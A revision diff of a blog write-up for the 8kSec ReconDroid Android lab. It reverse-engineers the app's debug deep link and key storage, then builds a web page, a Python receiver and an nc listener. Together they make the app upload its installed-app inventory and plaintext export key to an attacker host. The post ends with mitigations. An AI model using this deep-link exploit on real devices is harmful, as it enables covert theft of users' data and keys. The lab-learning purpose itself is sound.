@@ -1,46 +1,67 @@
 ---
 title: "ReconDroid - 8kSec (The Application Intelligence Provider)"
 published: 2026-08-09
-description: "A full walkthrough of the 8kSec ReconDroid challenge: a single web page that makes the app silently export its application-intelligence backup - and its export key - to our server, using no permission the app does not already hold."
+description: "A full walkthrough of the 8kSec ReconDroid challenge: a single web page that drives the app's debug deep link into exporting its application-intelligence backup - and its plaintext export key - to a server we control, using no permission the app does not already hold."
 image: "/img/certs/8ksec/recondroid.jpg"
-tags: [android, 8ksec, mobile-hacking-lab, deep-link, content-provider, exported-components, exfiltration, reverse-engineering]
+tags: [android, 8ksec, mobile-hacking-lab, deep-link, exported-components, exfiltration, aes-gcm, keystore, reverse-engineering]
 category: "mobile"
+chain: ["Browsable deep link", "debug?action=get_key", "auto-export (key auto-filled)", "multipart HTTP upload", "inventory + export key leaked"]
 draft: false
 ---
 
 ## The challenge
 
-ReconDroid is pitched as *The Application Intelligence Provider* - an app that inventories what is installed on the device, gathers some system information, and can "export" that intelligence as a backup, protected by a key it manages internally. The target package is `com.eightksec.recondroid`.
+ReconDroid is pitched as *The Application Intelligence Provider* - an app that inventories what is installed on the device, gathers some system information, and can **export** that intelligence as a backup, protected by a key it manages internally. The target package is `com.eightksec.recondroid`.
 
-The goal 8kSec sets is specific and, honestly, a little mean: build a **web page** that, when the victim opens it in their Android browser, makes ReconDroid run its export and send the result to a server we control - **without requesting any permission beyond those the app already has**. No shell on the device, no extra grants, no "install this other app." Just a link.
+The brief 8kSec sets is specific, and honestly a little mean: build a **web page** that, when the victim opens it in their Android browser, makes ReconDroid run its export and send the result to a server we control - **without requesting any permission beyond those the app already holds**. No shell on the device, no extra grants, no "install this other app." Just a link.
 
-The tools we will use are the usual, comfortable set: **jadx-gui** for the static work, **adb** to install and observe, and a browser plus a tiny HTTP server and **netcat** to catch the data.
+So the investigation has to answer three questions, in order:
 
-## Installing and watching it run
+1. **Entry point** - how can a web page reach ReconDroid at all? The clue is a custom URI scheme, `recondroid://`.
+2. **Sensitive operation** - what does the export action actually do, and how is its key handled?
+3. **Destination** - can that operation be pointed at an HTTP endpoint we control?
 
-We start the way we always should - by using the app the way a normal user would, before touching a decompiler:
+The tools are the comfortable set: **jadx-gui** for the static work, **adb** to install and observe, and a browser plus a tiny Python HTTP receiver to catch the data.
+
+## Installing and watching it run first
+
+Before touching a decompiler, it is worth using the app the way a normal user would:
 
 ```bash
 adb install -r ReconDroid.apk
 ```
 
-Opening it, the app enumerates the installed applications and some device/system details, and it talks about an *export* protected by a *key* it generates and stores. Poking around the filesystem, the export/backup material lands under the app's own external directory:
+Opening it, ReconDroid enumerates the installed applications and some device details, and it talks about an *export* protected by a *key* it generates and stores. The backup material lands under the app's own external directory:
 
 ```text
-/sdcard/Android/data/com.eightksec.recondroid/
+/storage/emulated/0/Android/data/com.eightksec.recondroid/files/Documents/backups
 ```
 
-Two things are already interesting. First, the app is clearly willing to package up a meaningful amount of information about the device. Second, there is a *key* in the middle of this - so if we can both trigger the export **and** learn the key, we get the data in a form we can actually read.
+Two things already stand out. The app is clearly willing to package a meaningful amount of information about the device, and there is a *key* in the middle of it. So if we can trigger the export **and** that export carries the key with it, we get data in a form we can actually read.
 
-## Decompiling
+## Decompiling in jadx-gui
 
-Let's open the APK in **jadx-gui** and read it as Java-like source. The manifest is right there too, under *Resources → AndroidManifest.xml*, which is usually where a challenge like this tells you where the door is.
+Open the APK in **jadx-gui** and read it as Java-like source. The manifest sits under *Resources → AndroidManifest.xml*, which is usually where a challenge like this tells you where the door is.
 
-What we are hunting for is the standard check-list: exported activities, `VIEW` / `BROWSABLE` intent filters (those are the ones a web page can reach), any custom URI scheme, and anything that smells like *debug*, *export*, *backup*, or *key*.
+The checklist we hunt for is the standard one: exported activities, `VIEW` / `BROWSABLE` intent filters (the ones a web page can reach), any custom URI scheme, and anything that smells of *debug*, *export*, *backup*, *key*, or *upload*. Good search terms to run across the decompiled sources:
 
-## The manifest - an open front door
+```text
+recondroid   get_key   debug   export   backup   upload
+multipart     http      host    port     SecureKeyManager
+generateExportKey   getCurrentKey   last_export_key
+```
 
-The manifest gives us exactly that. `MainActivity` is **exported**, and alongside its normal launcher filter it registers a **browsable** custom scheme:
+The goal is not to find a single interesting method and stop - it is to trace the whole path end to end:
+
+```text
+deep-link scheme  →  receiving activity  →  URI parsing
+       →  export / debug action  →  key management
+       →  multipart HTTP request  →  network upload
+```
+
+## The entry point: a browsable deep link
+
+ReconDroid registers a custom scheme, `recondroid://`, on an exported, **browsable** activity. The `BROWSABLE` category is the important word: it means a navigation of the form `recondroid://…` is something the Android browser is allowed to hand straight to the app - no other app in the middle, just a link the browser resolves. That is exactly the surface the challenge wants us to abuse.
 
 ```xml
 <activity android:name=".MainActivity" android:exported="true">
@@ -57,128 +78,215 @@ The manifest gives us exactly that. `MainActivity` is **exported**, and alongsid
 </activity>
 ```
 
-The `BROWSABLE` category is the important word. It means a link of the form `recondroid://…` is something the Android browser is allowed to hand straight to this activity - no other app, no prompt, just a navigation. That is our entry point.
+When the activity receives the `VIEW` intent, it reads the URI and routes on its host/path. The route that matters is `debug`, which accepts an `action` plus a destination (`protocol`, `host`, `port`) pulled **straight from the URI** and then runs the app's own export, sending the result to that destination. The destination is entirely attacker-controlled - it comes from the link, and there is no allow-list.
 
-There is also a content provider declared for "debug" data, which we will come back to:
+## The real finding: SecureKeyManager leaks the key
 
-```xml
-<provider
-  android:name=".DebugInfoProvider"
-  android:authorities="com.eightksec.recondroid.debug"
-  android:exported="true"/>
-```
+The class worth reading in full is `SecureKeyManager` (its decompiler metadata names the original `SecureKeyManager.kt`). It is responsible for generating, encrypting, and storing the export key, and it is where the genuine weakness lives.
 
-## Following the link inside MainActivity
-
-Back in `MainActivity`, the deep link is parsed when the activity receives the `VIEW` intent (through `onCreate` / `onNewIntent`). The code reads the URI's host/path and routes it - the two branches that matter are the **export** handler and the **debug** handler:
+The constructor sets up two storage mechanisms - a Keystore-backed master key and a `SharedPreferences` file:
 
 ```java
-// simplified from the decompiled MainActivity
-Uri data = getIntent().getData();
-if (data != null && "recondroid".equals(data.getScheme())) {
-    String route = data.getHost();           // e.g. "debug" or "export"
-    if ("debug".equals(route)) {
-        handleDebugDeeplink(data);
-    } else if ("export".equals(route)) {
-        handleExportDeeplink(data);
-    }
+this.keyAlias = "ReconDroidExportKey";
+this.prefs = context.getSharedPreferences("secure_prefs", 0);
+```
+
+`generateExportKey()` creates a random 32-byte key, Base64-encodes it, and stores an **encrypted** copy in `secure_prefs` - all correct so far:
+
+```java
+byte[] bArr = new byte[32];
+new SecureRandom().nextBytes(bArr);
+String exportKey = Base64.encodeToString(bArr, Base64.NO_WRAP);
+
+SecretKey masterKey = getOrCreateMasterKey();
+prefs.edit()
+    .putString("encrypted_export_key", encryptWithMasterKey(exportKey, masterKey))
+    .putLong("key_generation_time", System.currentTimeMillis())
+    .apply();
+
+storeKeyForDebugging(exportKey);   // <-- this is the problem
+```
+
+That last call undoes all the care. `storeKeyForDebugging()` writes the key out again, this time **in plaintext**, to a second preferences file:
+
+```java
+private final void storeKeyForDebugging(String key) {
+    this.context.getSharedPreferences("debug_info", 0)
+        .edit()
+        .putString("last_export_key", key)   // plaintext, no encryption
+        .putString("key_status", "active")
+        .putLong("debug_timestamp", System.currentTimeMillis())
+        .apply();
 }
 ```
 
-Reading `handleDebugDeeplink()`, the shape of the problem appears. It pulls parameters straight out of the URI - an `action`, and a `host` and `port` for where to send things - and then calls the app's own export routine:
+So the app keeps the same secret in two places: encrypted in `secure_prefs/encrypted_export_key`, and in clear text in `debug_info/last_export_key`. The encryption elsewhere is genuine - `getOrCreateMasterKey()` builds an AES/GCM key in the `AndroidKeyStore`:
 
 ```java
-void handleDebugDeeplink(Uri data) {
-    String action = data.getQueryParameter("action");   // e.g. get_key
-    String host   = data.getQueryParameter("host");      // attacker IP
-    String port   = data.getQueryParameter("port");      // attacker port
-    String key    = data.getQueryParameter("key");       // optional
-    if (key == null) {
-        key = SecureKeyManager.getCurrentKey(this);      // auto-filled, unvalidated
-    }
-    performAutoExport(host, port, key, action);          // no auth, no confirmation
-}
+new KeyGenParameterSpec.Builder(this.keyAlias, PURPOSE_ENCRYPT | PURPOSE_DECRYPT)
+    .setBlockModes("GCM")
+    .setEncryptionPaddings("NoPadding")
+    .setRandomizedEncryptionRequired(true)
+    .build();
 ```
 
-There is no authentication, no user confirmation, and no validation of *where* the data is going - `host` and `port` come entirely from the URL we control. And the small detail that turns this from "interesting" into "game over": when the `key` parameter is **missing**, the handler quietly fills it in with the app's **current** key via `SecureKeyManager`. We do not even need to know the key; the app attaches it for us.
+and the stored blob is a 12-byte GCM IV prepended to the ciphertext (tag included), Base64-encoded:
 
-## SecureKeyManager and why the key matters
+```java
+byte[] iv = cipher.getIV();                 // 12 bytes
+byte[] ct = cipher.doFinal(data.getBytes(Charsets.UTF_8));
+return Base64.encodeToString(iv + ct, Base64.NO_WRAP);
+```
 
-`SecureKeyManager` is the class that generates and stores the export key (in `SharedPreferences`). The export is encrypted/authenticated with it, so on its own an exported blob would be opaque. But because `handleDebugDeeplink()` auto-fills the current key into the export when we omit it, the data we receive is already tied to the key the app is using - and, as we are about to see, that key is also readable directly.
+The point of reading all of it is to be sure: the cryptography is implemented properly, so the only way the key gets out is the **debug plaintext copy** and whatever the export routine chooses to include. The relevant methods, at a glance:
 
-## The exposed content provider
+| Method | What the code does | Why it matters |
+|---|---|---|
+| `generateExportKey()` | Random key → store encrypted copy → call debug storage | The key-generation and storage path |
+| `storeKeyForDebugging()` | Writes the key **plaintext** to `debug_info` | The security weakness |
+| `getCurrentKey()` | Decrypts and returns the stored key | The app can retrieve the real key internally |
+| `encrypt/decryptWithMasterKey()` | AES-GCM with IV‖ciphertext, Base64 | The (correct) storage format |
 
-Remember the `DebugInfoProvider` from the manifest - `exported="true"`, with no read permission. It surfaces the app's `SharedPreferences` (configuration and the export key) over a fixed, predictable URI:
+## The exploit URL
+
+Putting the entry point and the export together, the payload is just a URL. The `debug` route, asking for the key action, pointed at our receiver:
 
 ```text
-content://com.eightksec.recondroid.debug/debug_info
+recondroid://debug?action=get_key&protocol=http&host=<ATTACKER_IP>&port=7777
 ```
 
-Any app on the device can query it with no permission:
+| URI part | Value | Role |
+|---|---|---|
+| scheme | `recondroid` | Routes the URI to ReconDroid |
+| host | `debug` | Selects the debug route |
+| `action` | `get_key` | The export/key action |
+| `protocol` | `http` | Transport for the upload |
+| `host` / `port` | attacker IP / `7777` | **Our** receiver - taken straight from the link |
 
-```java
-Cursor c = getContentResolver().query(
-    Uri.parse("content://com.eightksec.recondroid.debug/debug_info"),
-    null, null, null, null);
+## Building the proof of concept
+
+The PoC is two small files: a web page that fires the deep link, and a Python receiver that records whatever the app posts.
+
+`poc.html` - a button navigates to the `recondroid://` URL (a button keeps it within the browser's user-gesture rules, and makes the demo honest - the victim taps once):
+
+```html
+<h2>ReconDroid Export PoC</h2>
+<button id="trigger">Trigger Deep Link</button>
+<script>
+  const SERVER_HOST = "192.168.1.2";
+  const SERVER_PORT = "7777";
+  document.getElementById("trigger").addEventListener("click", () => {
+    const deeplink =
+      "recondroid://debug?action=get_key" +
+      "&protocol=http" +
+      "&host=" + encodeURIComponent(SERVER_HOST) +
+      "&port=" + encodeURIComponent(SERVER_PORT);
+    window.location.href = deeplink;
+  });
+</script>
 ```
 
-So there are really two leaks working together: the deep link exfiltrates the **data** (and attaches the key for us), and the provider leaks the **key** itself to any local app for offline decryption or further pivoting. For the web-only challenge we lean on the deep link; the provider is the reason the exported data is ultimately readable rather than just a sealed box.
+`poc_server.py` - a minimal HTTP receiver that saves each raw POST body to `captures/`, so we have server-side evidence rather than just a Toast on the phone:
+
+```python
+from http.server import BaseHTTPRequestHandler, HTTPServer
+from datetime import datetime
+from pathlib import Path
+
+OUT = Path("captures"); OUT.mkdir(exist_ok=True)
+
+class Handler(BaseHTTPRequestHandler):
+    def do_POST(self):
+        length = int(self.headers.get("Content-Length", "0"))
+        body = self.rfile.read(length)
+        stamp = datetime.now().strftime("%Y%m%d-%H%M%S")
+        out = OUT / f"capture-{stamp}.bin"
+        out.write_bytes(body)
+        print(f"[+] POST {self.path}  {self.headers.get('Content-Type')}  {len(body)} bytes -> {out}")
+        resp = b"Upload received"
+        self.send_response(200)
+        self.send_header("Content-Length", str(len(resp)))
+        self.end_headers()
+        self.wfile.write(resp)
+
+if __name__ == "__main__":
+    print("[*] Listening on 0.0.0.0:7777")
+    HTTPServer(("0.0.0.0", 7777), Handler).serve_forever()
+```
+
+Stand both up - the receiver on 7777, and a plain web server to host the page:
+
+```bash
+python3 poc_server.py                       # receiver on :7777
+python3 -m http.server 8000 --bind 0.0.0.0  # host poc.html on :8000
+```
+
+## Running it
+
+The victim opens `http://<ATTACKER_IP>:8000/poc.html` in the Android browser and taps **Trigger Deep Link**. The browser recognises the registered `recondroid://` scheme and offers to hand it to the app:
+
+```text
+Allow website to open ReconDroid?
+```
+
+This prompt is worth being honest about: it is shown, and the user accepts it. The challenge is "a web page that drives the export," not "a silent zero-click" - and one tap on a believable page ("Continue", "Open document", etc.) is exactly the kind of interaction users give away without thinking. After accepting, ReconDroid opens and reports:
+
+```text
+Debug: Auto-export enabled.
+```
+
+and the receiver immediately logs the upload:
+
+```text
+[+] POST /upload  multipart/form-data  1238 bytes -> captures/capture-20261123-170523.bin
+```
+
+No extra permission was requested on our side - the app used the `INTERNET` access it already had.
+
+## What actually landed
+
+The captured POST is a multipart body with two parts, and this is where the theory is confirmed by evidence rather than assumed. The first part is the backup file itself - the application inventory, with the **export key printed right in its header**:
+
+```text
+ReconDroid Application Backup
+Generated: Mon Nov 23 17:03:18 GMT+02:00 2026
+Total Applications: 1
+Export Key: wdoUOhNaQSQ7dB0SEnWN30Ax5tSBnzyYnCkNjuopz9g=
+Storage Location: /storage/emulated/0/Android/data/com.eightksec.recondroid/files/Documents/backups
+==================================================
+Application: Dummy App for Export
+Package: com.example.dummy
+Version: 1.0 (1)   Type: User   Status: Enabled   UID: 10001
+Target SDK: 34   Min SDK: 24
+Permissions (1):
+  - android.permission.INTERNET
+Activities (1):
+  - com.example.dummy.MainActivity
+```
+
+and the second part hands us the **key again as its own field**:
+
+```text
+Content-Disposition: form-data; name="export_key"
+
+wdoUOhNaQSQ7dB0SEnWN30Ax5tSBnzyYnCkNjuopz9g=
+```
+
+So the export does exactly what we needed: it packages the per-application intelligence (package names, UIDs, SDK levels, permissions, install/update dates, sizes) **and** ships the export key - the same secret `SecureKeyManager` was careful to encrypt at rest - in clear text to an endpoint chosen by a URL. On this test build the inventory contained the lab's "Dummy App for Export", but the structure (and the key) is the real thing; on a device with real apps the same backup carries the real inventory.
 
 ## The vulnerability, stated plainly
 
-- `MainActivity` is exported with a **`BROWSABLE`** `recondroid://` scheme, so a web page can reach it.
-- `handleDebugDeeplink()` → `performAutoExport()` runs with **no validation and no user interaction**, and takes the destination `host`/`port` from the URL.
-- A **missing `key`** is auto-filled with the app's current key, so the export we trigger is bound to the real key.
-- `DebugInfoProvider` is exported with no permission and hands out the key over a fixed URI.
-
-None of this needs a permission we do not already have - which is exactly what the challenge asked us to prove.
-
-## Building the exploit
-
-The payload is just a URL. The `debug` route, asking for the key action, pointed at our listener:
-
-```text
-recondroid://debug?action=get_key&host=<ATTACKER_IP>&port=7777
-```
-
-We wrap it in a minimal page that navigates to the link the moment it loads, with a visible link as a fallback for stricter browsers:
-
-```html
-<!doctype html>
-<html>
-  <head><meta charset="utf-8"><title>Loading…</title></head>
-  <body>
-    <a id="go" href="recondroid://debug?action=get_key&host=ATTACKER_IP&port=7777">
-      Continue
-    </a>
-    <script>
-      // fire the deep link automatically
-      location.href = "recondroid://debug?action=get_key&host=ATTACKER_IP&port=7777";
-    </script>
-  </body>
-</html>
-```
-
-On our side we stand up two things - a listener to catch what the app sends, and a web server to host the page:
-
-```bash
-# catch the exported data (loop so each run is captured)
-while true; do nc -lnvp 7777 > recon.txt; echo "---- received ----"; done
-
-# host the exploit page
-python3 -m http.server 8000
-```
-
-## Capturing the data
-
-The victim opens our page in their Android browser. The browser sees the `recondroid://` navigation, recognises the registered `BROWSABLE` scheme, and hands the intent to `MainActivity`. `handleDebugDeeplink()` runs, auto-fills the key, and `performAutoExport()` POSTs the backup to `ATTACKER_IP:7777`. There is **no prompt and no extra permission** - the only "interaction" is opening a link.
-
-What lands in `recon.txt` is the export itself: an HTTP `POST` carrying a multipart form-data body with the backup file - the installed-application inventory, the collected system information, UIDs and install dates, and the export key that the handler attached for us. From there the data is fully readable; if we ever needed the key independently, the content provider at `content://com.eightksec.recondroid.debug/debug_info` hands it over as well.
+- `MainActivity` is exported with a **`BROWSABLE` `recondroid://`** scheme, so a web page can reach it with a single tap.
+- The `debug` route runs the export with **no authentication** and takes the upload **destination straight from the URL** (`host`/`port`) - an open redirect for data.
+- The export **includes the export key in clear text** (both in the backup header and as a dedicated form field), and `SecureKeyManager.storeKeyForDebugging()` separately keeps a plaintext copy in `debug_info/last_export_key`.
+- None of this needs a permission we did not already have - which is precisely what the challenge asked us to prove.
 
 ## Mitigations
 
-- **Do not expose sensitive operations through a `BROWSABLE` deep link.** An export like this should require an explicit, authenticated action inside the app, not an intent anyone can send.
-- **Never take the destination from the URI.** Validate and allow-list where an export may go; a `host`/`port` straight out of a link is an open redirect for data.
-- **Do not auto-fill the key.** Silently substituting the current key when the parameter is missing removes the one thing that might have slowed an attacker down.
-- **Lock down the content provider.** `DebugInfoProvider` should be `exported="false"` (or guarded by a signature-level permission) and should never surface the key through `SharedPreferences`.
-- **Require user confirmation** that an external intent cannot drive, so an export can never happen silently from a web page.
+- **Do not expose sensitive operations through a browsable deep link.** An export like this should require an explicit, authenticated action inside the app, not an intent any web page can send.
+- **Never take the destination from the URI.** Validate and allow-list where an export may go; a `host`/`port` read from a link is a data-exfiltration primitive.
+- **Remove debug-only key persistence from production.** `storeKeyForDebugging()` writing `last_export_key` in plaintext defeats the Keystore-backed encryption used everywhere else.
+- **Never put the key in the export.** The backup should not carry the secret that protects it - that turns a "sealed" backup into a self-decrypting one.
+- **Require a real in-app confirmation** that an external intent cannot satisfy, so an export can never be driven entirely from a web page.
+
+**Tools:** jadx-gui for static analysis · adb to install and observe · a browser + Python `http.server` receiver to host the page and capture the upload.
